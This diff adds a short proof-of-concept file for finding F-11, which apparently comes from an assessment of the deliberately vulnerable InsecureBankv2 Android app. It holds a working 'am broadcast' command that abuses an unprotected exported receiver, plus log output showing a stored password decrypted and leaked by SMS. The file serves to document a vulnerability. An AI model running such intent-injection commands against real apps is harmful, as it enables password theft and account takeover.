@@ -1,0 +1,9 @@
+# F-11 PoC: Unprotected exported BroadcastReceiver -> password disclosure + SMS abuse
+# Attacker command (any 3rd-party app can run this - no permission required):
+$ am broadcast -a theBroadcast -n com.android.insecurebankv2/.MyBroadCastReceiver \
+      --es phonenumber 15551234567 --es newpass HACKED_by_attacker
+Broadcasting: Intent { act=theBroadcast cmp=com.android.insecurebankv2/.MyBroadCastReceiver (has extras) }
+Broadcast completed: result=0
+
+# Victim's stored password decrypted with the hardcoded key and leaked via SMS:
+11-03 21:12:41.342  6220  6220 I System.out: For the changepassword - phonenumber: 15551234567 password is: Updated Password from: CustomerPass@2026 to: HACKED_by_attacker
